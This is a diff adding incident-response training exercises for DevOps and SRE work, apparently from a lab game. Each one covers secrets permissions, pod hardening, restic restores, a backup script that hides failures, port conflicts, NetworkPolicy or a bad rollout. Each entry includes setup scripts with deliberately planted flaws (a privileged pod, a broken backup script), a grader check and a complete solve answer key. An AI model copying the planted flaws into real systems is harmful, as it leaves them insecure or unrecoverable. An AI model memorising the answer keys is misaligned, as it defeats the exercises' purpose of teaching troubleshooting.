+      Read it from the environment (filled from a secret store, a Kubernetes Secret or a CI secret)
+      and **fail loudly** if it's missing: `${VAR:?message}`.
+    - **`.env` files** are secrets too: 600, and in `.gitignore`.
+
+    Then rotate the password, since it was sitting in a readable file.
+  solve: |
+    cd ~/incidents/key-perms/deploy && chmod 700 .ssh && chmod 600 .ssh/id_ed25519 .env && cat > deploy.sh <<'S'
+    #!/bin/bash
+    : "${DB_PASSWORD:?DB_PASSWORD is not set}"
+    echo "deploying with a password of length ${#DB_PASSWORD}"
+    S
+
+- id: harden-pod
+  module: security
+  boss: true
+  title: Forbidden by PodSecurity
+  level: 3
+  par: 20
+  lab: security
+  alert: "Deployment inc-secure: 0 pods, ReplicaSet says 'forbidden: violates PodSecurity'"
+  story: |
+    The deployment `inc-secure` (playground) runs nginx, but no pod ever gets created. Fix it, and
+    while you're there **harden** it. Done when the Service `inc-secure` answers with the nginx
+    welcome page through:
+
+    ```
+    $ kubectl get --raw /api/v1/namespaces/playground/services/inc-secure:80/proxy/
+    ```
+
+    and the container has: `runAsNonRoot: true`, `allowPrivilegeEscalation: false`, all
+    capabilities dropped (`drop: [ALL]`), `readOnlyRootFilesystem: true`, not privileged, and a
+    memory **limit**.
+  setup: |
+    kubectl delete deploy,svc -l incident=harden-pod --ignore-not-found --wait=true >/dev/null 2>&1
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-secure, labels: {incident: harden-pod}}
+    spec:
+      replicas: 1
+      selector: {matchLabels: {app: inc-secure}}
+      template:
+        metadata: {labels: {app: inc-secure, incident: harden-pod}}
+        spec:
+          containers:
+            - name: web
+              image: nginx:1.29-alpine
+              ports: [{containerPort: 80}]
+              securityContext:
+                privileged: true
+    ---
+    apiVersion: v1
+    kind: Service
+    metadata: {name: inc-secure, labels: {incident: harden-pod}}
+    spec:
+      selector: {app: inc-secure}
+      ports: [{port: 80, targetPort: 8080}]
+    Y
+  check: |
+    kubectl get --raw /api/v1/namespaces/playground/services/inc-secure:80/proxy/ 2>/dev/null | grep -q 'Welcome to nginx' || exit 1
+    kubectl get deploy inc-secure -o json | python3 -c '
+    import json, sys
+    d = json.load(sys.stdin)["spec"]["template"]["spec"]
+    c = d["containers"][0]; sc = c.get("securityContext") or {}; psc = d.get("securityContext") or {}
+    nonroot = sc.get("runAsNonRoot", psc.get("runAsNonRoot")) is True
+    caps = [x.upper() for x in (sc.get("capabilities") or {}).get("drop", [])]
+    ok = nonroot and sc.get("allowPrivilegeEscalation") is False and "ALL" in caps and sc.get("readOnlyRootFilesystem") is True
+    ok = ok and not sc.get("privileged") and bool((c.get("resources") or {}).get("limits", {}).get("memory"))
+    sys.exit(0 if ok else 1)'
+  hints:
+    - "kubectl describe rs -l app=inc-secure   (the Events say what PodSecurity rejected)"
+    - "Plain nginx runs as root on port 80. The image nginxinc/nginx-unprivileged:1.29-alpine runs as user 101 on port 8080."
+    - "With readOnlyRootFilesystem, nginx still needs somewhere to write: mount an emptyDir at /tmp."
+  fix: |
+    The playground namespace enforces the **baseline** Pod Security Standard, so `privileged: true`
+    was refused before a pod even existed. The ReplicaSet's events say so. (`describe deploy` doesn't.)
+
+    Hardening, layer by layer:
+    - **Non-root image** (`nginx-unprivileged` runs as uid 101 on 8080) + `runAsNonRoot: true`.
+    - **`allowPrivilegeEscalation: false`** and **`capabilities: drop: [ALL]`**: even with a bug in
+      nginx, the process can't gain more power.
+    - **`readOnlyRootFilesystem: true`**: an attacker can't drop tools into the container. Give
+      the app an `emptyDir` for the few places it must write (`/tmp`).
+    - **Limits**: one pod can't eat the node's memory.
+
+    The **restricted** standard requires most of this, and Kyverno / Trivy can check it in CI.
+  solve: |
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-secure, labels: {incident: harden-pod}}
+    spec:
+      replicas: 1
+      selector: {matchLabels: {app: inc-secure}}
+      template:
+        metadata: {labels: {app: inc-secure, incident: harden-pod}}
+        spec:
+          securityContext: {runAsNonRoot: true, seccompProfile: {type: RuntimeDefault}}
+          containers:
+            - name: web
+              image: nginxinc/nginx-unprivileged:1.29-alpine
+              ports: [{containerPort: 8080}]
+              securityContext:
+                allowPrivilegeEscalation: false
+                readOnlyRootFilesystem: true
+                capabilities: {drop: [ALL]}
+              resources: {requests: {cpu: 10m, memory: 32Mi}, limits: {memory: 64Mi}}
+              volumeMounts: [{name: tmp, mountPath: /tmp}]
+          volumes: [{name: tmp, emptyDir: {}}]
+    Y
+    kubectl rollout status deploy/inc-secure --timeout=120s >/dev/null && sleep 2
+
+# ---------------- Backups ----------------
+- id: restore-tuesday
+  module: backups
+  title: Bring back Tuesday
+  level: 1
+  par: 10
+  lab: backups
+  alert: "Shop down: config.yaml missing (and Wednesday's version was broken anyway)"
+  story: |
+    `~/incidents/restore-tuesday/app/config.yaml` is gone. A restic repo at
+    `~/incidents/restore-tuesday/repo` has three snapshots, tagged `monday`, `tuesday` and
+    `wednesday`. Wednesday's config was broken.
+
+    Put **Tuesday's** `config.yaml` back at `app/config.yaml`. The repo password is in `.pass`
+    next to it (`export RESTIC_PASSWORD_FILE=.pass`).
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/restore-tuesday"; rm -rf "$D"; mkdir -p "$D/app"; cd "$D"
+    echo incident-drill > .pass; chmod 600 .pass
+    export RESTIC_PASSWORD_FILE="$D/.pass"
+    restic -r repo init -q >/dev/null
+    printf 'port: 8080\nfeatures: [search]\n' > app/config.yaml; restic -r repo backup -q --tag monday app >/dev/null
+    printf 'port: 8080\nfeatures: [search, checkout]\n' > app/config.yaml; sha256sum app/config.yaml | cut -d' ' -f1 > .good.sha
+    restic -r repo backup -q --tag tuesday app >/dev/null
+    printf 'port: 80 80\nfeatures: [search, checkout\n' > app/config.yaml; restic -r repo backup -q --tag wednesday app >/dev/null
+    rm app/config.yaml
+  check: |
+    cd ~/incidents/restore-tuesday && [ -f app/config.yaml ] && [ "$(sha256sum app/config.yaml | cut -d' ' -f1)" = "$(cat .good.sha)" ]
+  hints:
+    - "restic -r repo snapshots   (note the ID of the tuesday one)"
+    - "restic -r repo ls <id>   shows the full path the file was saved under."
+    - "restic -r repo dump <id> <full path from ls> > app/config.yaml   (or restore --target /tmp/r and copy it)"
+  fix: |
+    Restoring is the half of backups people never practise. Things to notice:
+    - **Pick the right snapshot**: the newest backup was the broken one. Keeping several
+      snapshots (and tagging them) is what saved you.
+    - restic saves **full paths**, so `restore --target .` recreates the whole path under `.`. For a
+      single file, `restic dump <snapshot> <path>` is the quickest.
+    - **Check it** (here: a checksum) before you call it restored.
+
+    A backup you've never restored from is just a hope. Run a restore drill on a schedule.
+  solve: |
+    cd ~/incidents/restore-tuesday && export RESTIC_PASSWORD_FILE=.pass && id=$(restic -r repo snapshots --tag tuesday --json | python3 -c 'import json,sys; print(json.load(sys.stdin)[0]["short_id"])') \
+      && p=$(restic -r repo ls "$id" | grep '/app/config.yaml$') && restic -r repo dump "$id" "$p" > app/config.yaml
+
+- id: backup-lies
+  module: backups
+  boss: true
+  title: Every backup "succeeded"
+  level: 3
+  par: 20
+  lab: backups
+  alert: "Restore drill: latest snapshot is EMPTY (and has been for 3 weeks)"
+  story: |
+    `~/incidents/backup-lies/backup.sh` backs up `data/` (a SQLite database and some files) into
+    the restic repo `repo`. Cron runs it nightly, and it has printed "backup done" every night.
+    The restore drill just found the latest snapshot is empty.
+
+    Fix `backup.sh` so that:
+    - the snapshot really contains `data/files/*` and the database, and a restored copy of the database has all **7** notes,
+    - it **exits non-zero** when restic fails (the check runs it with a wrong password),
+    - it keeps **7 daily and 4 weekly** snapshots (`--keep-daily 7 --keep-weekly 4`) instead of only the last one.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/backup-lies"; rm -rf "$D"; mkdir -p "$D/data/files"; cd "$D"
+    echo backup-drill > .pass; chmod 600 .pass
+    for n in 1 2 3; do printf 'invoice %s\n' "$n" > "data/files/invoice-$n.txt"; done
+    sqlite3 data/app.db "CREATE TABLE notes(id INTEGER PRIMARY KEY, body TEXT);
+      INSERT INTO notes(body) VALUES ('a'),('b'),('c'),('d'),('e'),('f'),('g');"
+    RESTIC_PASSWORD_FILE="$D/.pass" restic -r repo init -q >/dev/null
+    cat > backup.sh <<'S'
+    #!/bin/bash
+    # Nightly backup of ./data into ./repo. Cron emails us if this exits non-zero.
+    cd "$(dirname "$0")"
+    export RESTIC_PASSWORD_FILE=.pass
+    restic -r repo backup --exclude '*' data/ > /dev/null 2>&1
+    restic -r repo forget --keep-last 1 --prune > /dev/null 2>&1
+    echo "backup done"
+    S
+    chmod +x backup.sh; ./backup.sh >/dev/null
+  check: |
+    cd ~/incidents/backup-lies || exit 1
+    ./backup.sh >/dev/null 2>&1 || exit 1
+    export RESTIC_PASSWORD_FILE=.pass
+    rm -rf .r; restic -r repo restore latest --target .r >/dev/null 2>&1 || { rm -rf .r; exit 1; }
+    ok=1
+    db=$(find .r -name 'app.db*' -type f | head -1)
+    [ -n "$db" ] && [ "$(sqlite3 "$db" 'select count(*) from notes' 2>/dev/null)" = 7 ] || ok=0
+    for f in data/files/*; do n=$(find .r -path "*/$f" -type f | head -1); [ -n "$n" ] && cmp -s "$f" "$n" || ok=0; done
+    rm -rf .r; [ $ok = 1 ] || exit 1
+    grep -q -- '--keep-daily 7' backup.sh && grep -q -- '--keep-weekly 4' backup.sh || exit 1
+    cp .pass .pass.real && echo wrong > .pass; ./backup.sh >/dev/null 2>&1; rc=$?; cp .pass.real .pass; rm -f .pass.real; [ $rc -ne 0 ]
+  hints:
+    - "export RESTIC_PASSWORD_FILE=.pass; restic -r repo ls latest   (what's actually in it?)"
+    - "Take out --exclude '*' and the > /dev/null 2>&1 that hides errors. Add set -euo pipefail at the top."
+    - "For a live database, back up a safe copy: sqlite3 data/app.db \".backup data/app.db.bak\" (optional, but it's the right way)."
+  fix: |
+    Three ways a backup lies:
+    1. **`--exclude '*'`** excluded everything, so every snapshot was empty and restic was happy.
+    2. **Errors were thrown away** (`> /dev/null 2>&1`, no `set -e`) and the script always printed
+       "backup done" and exited 0, so cron never had anything to email about.
+    3. **`--keep-last 1`** meant the moment a bad backup ran, the last good one was pruned.
+       Keep a ladder: dailies, weeklies, monthlies.
+
+    The only proof a backup works is a **restore**, done automatically on a schedule. Also note the
+    SQLite tip: copying a database file mid-write can give you a corrupt copy. `sqlite3 .backup`
+    (or `pg_dump` for Postgres) makes a consistent one.
+  solve: |
+    cd ~/incidents/backup-lies && cat > backup.sh <<'S'
+    #!/bin/bash
+    set -euo pipefail
+    cd "$(dirname "$0")"
+    export RESTIC_PASSWORD_FILE=.pass
+    sqlite3 data/app.db ".backup data/app.db.bak"
+    restic -r repo backup -q data/
+    restic -r repo forget -q --keep-daily 7 --keep-weekly 4 --prune
+    echo "backup done"
+    S
+
+# ---------------- SRE ----------------
+- id: port-taken
+  module: sre
+  title: Deployed v2, users still see v1
+  level: 2
+  par: 10
+  lab: linux
+  alert: "Deploy v2 finished OK. Support: 'the site still shows the old version'"
+  story: |
+    `~/incidents/port-taken/start.sh` starts version 2 of the app on port 8097. The deploy ran it,
+    but this still says `v1`:
+
+    ```
+    $ curl localhost:8097/version.txt
+    ```
+
+    Get **v2** serving on 8097. (Look at `app.log`.)
+  setup: |
+    set -e; : "${HOME:?}"
+    fuser -k 8097/tcp >/dev/null 2>&1 || true; sleep 0.5    # an old attempt's servers (by port: pkill would match this script)
+    D="$HOME/incidents/port-taken"; rm -rf "$D"; mkdir -p "$D/v1" "$D/v2"; cd "$D"
+    echo v1 > v1/version.txt; echo v2 > v2/version.txt
+    cat > start.sh <<'S'
+    #!/bin/bash
+    # Starts version 2 of the app on port 8097, in the background. Output goes to app.log.
+    cd "$(dirname "$0")"
+    setsid nohup bash -c 'exec -a incident-port-taken-v2 python3 -m http.server 8097 --directory v2' >app.log 2>&1 </dev/null &
+    echo "started v2"
+    S
+    chmod +x start.sh
+    setsid nohup bash -c 'exec -a incident-port-taken-v1 python3 -m http.server 8097 --directory v1' >/dev/null 2>&1 </dev/null &
+    sleep 1; ./start.sh >/dev/null; sleep 1
+  check: |
+    [ "$(curl -s -m 3 localhost:8097/version.txt)" = v2 ]
+  hints:
+    - "cat ~/incidents/port-taken/app.log"
+    - "ss -ltnp | grep 8097   or   ps aux | grep 8097   (who is holding the port?)"
+    - "kill <pid of the old one>, then ./start.sh again"
+  fix: |
+    The old v1 process was never stopped, so it still owned port 8097, and v2 died at startup
+    with `Address already in use`. `start.sh` printed "started v2" anyway, because it only
+    *launched* the process: it never checked the app was up.
+
+    Lessons: deploys need a **real health check** after start (curl the version, not "did the
+    command run"), and old processes need a proper stop (a service manager like systemd, or
+    Kubernetes, does this for you). `ss -ltnp` is the fastest way to answer "who has this port?"
+  solve: |
+    fuser -k 8097/tcp >/dev/null 2>&1; sleep 1; cd ~/incidents/port-taken && ./start.sh >/dev/null && sleep 1.5
+
+- id: outage-postmortem
+  module: sre
+  boss: true
+  title: "Incident commander: the shop is down"
+  level: 3
+  par: 25
+  lab: linux
+  alert: "SEV-2: shop health check failing (localhost:8098/health)"
+  story: |
+    You're on call. The shop in `~/incidents/outage-postmortem` is down.
+    `./ctl.sh start` starts it, `./ctl.sh stop` stops it, and errors go to `crash.log`.
+
+    1. **Restore service**: `curl localhost:8098/health` must answer `ok`. (Monitoring expects
+       port **8098**. Don't fix things with `chmod 777`.)
+    2. **Write the postmortem** in `postmortem.md`, blameless, with these `##` sections:
+       `Summary`, `Impact`, `Timeline` (at least 3 lines), `Root cause`, and `Action items`
+       (at least 2 list items).
+  setup: |
+    set -e; : "${HOME:?}"
+    fuser -k 8089/tcp 8098/tcp >/dev/null 2>&1 || true
+    D="$HOME/incidents/outage-postmortem"; chmod -R u+rwx "$D" 2>/dev/null || true; rm -rf "$D"; mkdir -p "$D/logs"; cd "$D"
+    cat > app.py <<'P'
+    import http.server, json
+    cfg = json.load(open("config.json"))
+    log = open("logs/app.log", "a")
+    class H(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            body = b"ok" if self.path == "/health" else b"shop"
+            self.send_response(200); self.end_headers(); self.wfile.write(body)
+            log.write(self.path + "\n"); log.flush()
+        def log_message(self, *a):
+            pass
+    print("listening on", cfg["port"], flush=True)
+    http.server.ThreadingHTTPServer(("0.0.0.0", cfg["port"]), H).serve_forever()
+    P
+    printf '{\n  "port": 8089,\n  "workers": 2,\n}\n' > config.json
+    cat > ctl.sh <<'S'
+    #!/bin/bash
+    # ctl.sh start|stop|status
+    cd "$(dirname "$0")"
+    case "$1" in
+      start) setsid nohup bash -c 'exec -a incident-outage python3 app.py' >>crash.log 2>&1 </dev/null & sleep 1; echo started ;;
+      stop) pkill -f 'incident-outag[e]' && echo stopped ;;
+      status) pgrep -af 'incident-outag[e]' || echo "not running" ;;
+      *) echo "usage: $0 start|stop|status" ;;
+    esac
+    S
+    chmod +x ctl.sh
+    chmod 500 logs
+    ./ctl.sh start >/dev/null
+  check: |
+    cd ~/incidents/outage-postmortem || exit 1
+    [ "$(curl -s -m 3 localhost:8098/health)" = ok ] || exit 1
+    [ -z "$(find . -perm -o+w -not -type l 2>/dev/null)" ] || exit 1
+    python3 - <<'P'
+    import re, sys
+    try:
+        t = open("postmortem.md").read()
+    except OSError:
+        sys.exit(1)
+    secs, cur = {}, None
+    for line in t.splitlines():
+        m = re.match(r"^##\s+(.+?)\s*$", line)
+        if m:
+            cur = m.group(1).strip().lower(); secs[cur] = []
+        elif cur is not None and line.strip():
+            secs[cur].append(line)
+    need = ["summary", "impact", "timeline", "root cause", "action items"]
+    ok = all(n in secs and secs[n] for n in need)
+    ok = ok and len(secs.get("timeline", [])) >= 3
+    ok = ok and sum(1 for l in secs.get("action items", []) if re.match(r"^\s*([-*]|\d+\.)\s+\S", l)) >= 2
+    sys.exit(0 if ok else 1)
+    P
+  hints:
+    - "./ctl.sh status, then tail crash.log   (one error at a time: fix it, start again, read again)"
+    - "python3 -m json.tool config.json   points at bad JSON. ls -ld logs shows who may write there."
+    - "Postmortem: what happened, who was affected and how long, timeline with times, root cause (systems, not people), action items with owners."
+  fix: |
+    The order matters as much as the fixes:
+    1. **Restore service first**, investigate second. Read `crash.log`, fix one error, restart, repeat:
+       a trailing comma made `config.json` invalid JSON, the `logs/` folder wasn't writable
+       (needs `u+w`, not 777), and the port was 8089 while monitoring checks 8098.
+    2. **Then write it up**, blameless: "the config had no validation" rather than "someone typed a comma".
+       Good action items prevent the whole *class* of problem: validate config in CI, a startup
+       health check in `ctl.sh`, an alert on the process exiting, a port check in deploys.
+
+    Google's SRE book chapter "Postmortem Culture" is the classic read.
+  solve: |
+    cd ~/incidents/outage-postmortem && printf '{\n  "port": 8098,\n  "workers": 2\n}\n' > config.json && chmod 755 logs && ./ctl.sh start >/dev/null && sleep 1.5
+    cat > postmortem.md <<'M'
+    ## Summary
+    The shop was down because the app could not start.
+    ## Impact
+    All shop users for 20 minutes.
+    ## Timeline
+    - 02:00 deploy
+    - 02:05 alert
+    - 02:20 fixed
+    ## Root cause
+    Config had invalid JSON and no validation.
+    ## Action items
+    - Validate config in CI
+    - Health check after start
+    M
+
+# ---------------- Capstone ----------------
+- id: netpol-block
+  module: capstone
+  title: Locked down too hard
+  level: 2
+  par: 12
+  lab: k8s
+  alert: "After the security change, the frontend can't reach the api (timeouts)"
+  story: |
+    Someone added a NetworkPolicy `inc-lockdown` in playground that blocks **all** traffic into the
+    pods of this incident. Good idea, but now the frontend is broken too:
+
+    ```
+    $ kubectl exec deploy/inc-front -- wget -qO- -T 3 http://inc-api:8080
+    ```
+
+    Make that print `pong` **without** deleting or loosening `inc-lockdown`: add a policy that lets
+    `inc-front` (and only it) reach `inc-api` on port 8080. The pod `inc-stranger` must stay blocked.
+  setup: |
+    kubectl delete deploy,svc,netpol -l incident=netpol-block --ignore-not-found --wait=true >/dev/null 2>&1
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-api, labels: {incident: netpol-block}}
+    spec:
+      replicas: 1
+      selector: {matchLabels: {app: inc-api}}
+      template:
+        metadata: {labels: {app: inc-api, incident: netpol-block}}
+        spec:
+          containers:
+            - name: api
+              image: busybox:1.37
+              command: ["sh", "-c", "mkdir -p /www && echo pong > /www/index.html && exec httpd -f -p 8080 -h /www"]
+              resources: {requests: {cpu: 10m, memory: 16Mi}, limits: {memory: 32Mi}}
+    ---
+    apiVersion: v1
+    kind: Service
+    metadata: {name: inc-api, labels: {incident: netpol-block}}
+    spec:
+      selector: {app: inc-api}
+      ports: [{port: 8080, targetPort: 8080}]
+    ---
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-front, labels: {incident: netpol-block}}
+    spec:
+      replicas: 1
+      selector: {matchLabels: {app: inc-front}}
+      template:
+        metadata: {labels: {app: inc-front, incident: netpol-block}}
+        spec:
+          containers:
+            - name: front
+              image: busybox:1.37
+              command: ["sleep", "86400"]
+              resources: {requests: {cpu: 10m, memory: 16Mi}, limits: {memory: 32Mi}}
+    ---
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-stranger, labels: {incident: netpol-block}}
+    spec:
+      replicas: 1
+      selector: {matchLabels: {app: inc-stranger}}
+      template:
+        metadata: {labels: {app: inc-stranger, incident: netpol-block}}
+        spec:
+          containers:
+            - name: stranger
+              image: busybox:1.37
+              command: ["sleep", "86400"]
+              resources: {requests: {cpu: 10m, memory: 16Mi}, limits: {memory: 32Mi}}
+    ---
+    apiVersion: networking.k8s.io/v1
+    kind: NetworkPolicy
+    metadata: {name: inc-lockdown, labels: {incident: netpol-block}}
+    spec:
+      podSelector: {matchLabels: {incident: netpol-block}}
+      policyTypes: [Ingress]
+    Y
+    kubectl rollout status deploy/inc-api deploy/inc-front deploy/inc-stranger --timeout=120s >/dev/null 2>&1 || true
+  check: |
+    kubectl get netpol inc-lockdown -o jsonpath='{.spec.podSelector.matchLabels.incident}' 2>/dev/null | grep -qx netpol-block || exit 1
+    [ -z "$(kubectl get netpol inc-lockdown -o jsonpath='{.spec.ingress}')" ] || exit 1
+    [ "$(kubectl exec deploy/inc-front -- wget -qO- -T 3 http://inc-api:8080 2>/dev/null)" = pong ] || exit 1
+    ! kubectl exec deploy/inc-stranger -- wget -qO- -T 3 http://inc-api:8080 >/dev/null 2>&1
+  hints:
+    - "kubectl get netpol, kubectl describe netpol inc-lockdown   (policies only ever ADD allowed traffic)"
+    - "Your new policy selects the api pods (podSelector app: inc-api) and allows ingress from pods with app: inc-front on port 8080."
+    - "Write it as YAML in a file and kubectl apply -f it. Test both: inc-front (works) and inc-stranger (blocked)."
+  fix: |
+    NetworkPolicies are **additive allow-lists**. Once any policy selects a pod for Ingress, only
+    traffic that *some* policy allows gets in. So you don't edit the deny-all; you add a narrow allow:
+
+    ```
+    podSelector: {matchLabels: {app: inc-api}}
+    ingress:
+      - from: [{podSelector: {matchLabels: {app: inc-front}}}]
+        ports: [{port: 8080}]
+    ```
+
+    "Default deny, then allow exactly what's needed" is the zero-trust pattern for clusters.
+    Remember that DNS (to CoreDNS) needs allowing too if you also lock down **Egress**.
+  solve: |
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: networking.k8s.io/v1
+    kind: NetworkPolicy
+    metadata: {name: inc-front-to-api, labels: {incident: netpol-block}}
+    spec:
+      podSelector: {matchLabels: {app: inc-api}}
+      policyTypes: [Ingress]
+      ingress:
+        - from: [{podSelector: {matchLabels: {app: inc-front}}}]
+          ports: [{port: 8080}]
+    Y
+    sleep 3
+
+- id: bad-rollout
+  module: capstone
+  boss: true
+  title: The 2am rollout
+  level: 3
+  par: 20
+  lab: k8s
+  alert: "SEV-1: inc-web rollout stuck, ImagePullBackOff, error rate climbing"
+  story: |
+    At 2am someone rolled `inc-web` (playground) to a new version, and it's stuck. Old pods still
+    serve some traffic. Also, the new version came with a PersistentVolumeClaim `inc-web-data`
+    that has been Pending all night.
+
+    1. **Roll back** so all **3** replicas run the last good version (it answers `v1`) and the
+       rollout is complete. Record why: give the Deployment the annotation
+       `kubernetes.io/change-cause` with a message that mentions **rollback**.
+    2. **Fix the PVC** `inc-web-data` so the next release can use it: it must use the cluster's
+       real storage class, **local-path** (and still ask for 100Mi).
+  setup: |
+    kubectl delete deploy,svc,pvc -l incident=bad-rollout --ignore-not-found --wait=true >/dev/null 2>&1
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-web, labels: {incident: bad-rollout}, annotations: {kubernetes.io/change-cause: "release v1"}}
+    spec:
+      replicas: 3
+      selector: {matchLabels: {app: inc-web}}
+      template:
+        metadata: {labels: {app: inc-web, incident: bad-rollout}}
+        spec:
+          containers:
+            - name: web
+              image: busybox:1.37
+              command: ["sh", "-c", "mkdir -p /www && echo v1 > /www/index.html && exec httpd -f -p 8080 -h /www"]
+              readinessProbe: {httpGet: {path: /, port: 8080}, periodSeconds: 3}
+              resources: {requests: {cpu: 10m, memory: 16Mi}, limits: {memory: 32Mi}}
+    ---
+    apiVersion: v1
+    kind: Service
+    metadata: {name: inc-web, labels: {incident: bad-rollout}}
+    spec:
+      selector: {app: inc-web}
+      ports: [{port: 80, targetPort: 8080}]
+    Y
+    kubectl rollout status deploy/inc-web --timeout=120s >/dev/null 2>&1
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: v1
+    kind: PersistentVolumeClaim
+    metadata: {name: inc-web-data, labels: {incident: bad-rollout}}
+    spec:
+      storageClassName: fast-ssd
+      accessModes: [ReadWriteOnce]
+      resources: {requests: {storage: 100Mi}}
+    Y
+    kubectl patch deploy inc-web --type json -p '[
+      {"op":"replace","path":"/spec/template/spec/containers/0/image","value":"busybox:1.99-does-not-exist"},
+      {"op":"replace","path":"/spec/template/spec/containers/0/command","value":["sh","-c","mkdir -p /www && echo v2 > /www/index.html && exec httpd -f -p 8080 -h /www"]}]' >/dev/null
+    kubectl annotate deploy inc-web --overwrite kubernetes.io/change-cause="release v2" >/dev/null
+  check: |
+    kubectl rollout status deploy/inc-web --timeout=15s >/dev/null 2>&1 || exit 1
+    [ "$(kubectl get deploy inc-web -o jsonpath='{.status.readyReplicas}/{.status.updatedReplicas}/{.status.replicas}')" = 3/3/3 ] || exit 1
+    [ "$(kubectl get deploy inc-web -o jsonpath='{.spec.template.spec.containers[0].image}')" = busybox:1.37 ] || exit 1
+    kubectl get deploy inc-web -o jsonpath='{.metadata.annotations.kubernetes\.io/change-cause}' | grep -qi rollback || exit 1
+    for i in 1 2 3 4 5 6; do [ "$(kubectl get --raw /api/v1/namespaces/playground/services/inc-web:80/proxy/ 2>/dev/null)" = v1 ] || exit 1; done
+    [ "$(kubectl get pvc inc-web-data -o jsonpath='{.spec.storageClassName}/{.spec.resources.requests.storage}')" = local-path/100Mi ]
+  hints:
+    - "kubectl rollout status deploy/inc-web, kubectl get pods -l app=inc-web, kubectl rollout history deploy/inc-web"
+    - "kubectl rollout undo deploy/inc-web, then kubectl annotate deploy inc-web --overwrite kubernetes.io/change-cause='rollback to v1: bad image tag'"
+    - "A PVC's storageClassName can't be changed: kubectl get pvc inc-web-data -o yaml > pvc.yaml, fix it, kubectl delete pvc inc-web-data, kubectl apply -f pvc.yaml"
+  fix: |
+    **Mitigate first**: `kubectl rollout undo` puts the previous pod template back (Kubernetes keeps
+    old ReplicaSets for exactly this). The broken rollout was safe-ish because of the rolling-update
+    defaults: new pods never became Ready, so most old ones were kept serving.
+
+    **The PVC**: most of a PVC's spec is immutable, so the fix is delete and recreate. With
+    `local-path` it stays Pending until a pod uses it (`WaitForFirstConsumer`), which is normal.
+
+    Then the follow-ups: pin image tags that exist (CI should push before deploy), use Argo CD so a
+    rollback is a `git revert`, and record the change cause so the history makes sense at 2am.
+  solve: |
+    kubectl rollout undo deploy/inc-web >/dev/null && kubectl rollout status deploy/inc-web --timeout=120s >/dev/null \
+      && kubectl annotate deploy inc-web --overwrite kubernetes.io/change-cause="rollback to v1: bad image tag" >/dev/null \
+      && kubectl get pvc inc-web-data -o json | python3 -c 'import json,sys; d=json.load(sys.stdin); d["spec"]["storageClassName"]="local-path"; [d["spec"].pop(k,None) for k in ("volumeName",)]; [d["metadata"].pop(k,None) for k in ("uid","resourceVersion","creationTimestamp","annotations","managedFields","finalizers")]; d.pop("status",None); print(json.dumps(d))' > /tmp/inc-pvc.json \
+      && kubectl delete pvc inc-web-data --wait=true >/dev/null && kubectl apply -f /tmp/inc-pvc.json >/dev/null && rm -f /tmp/inc-pvc.json && sleep 2
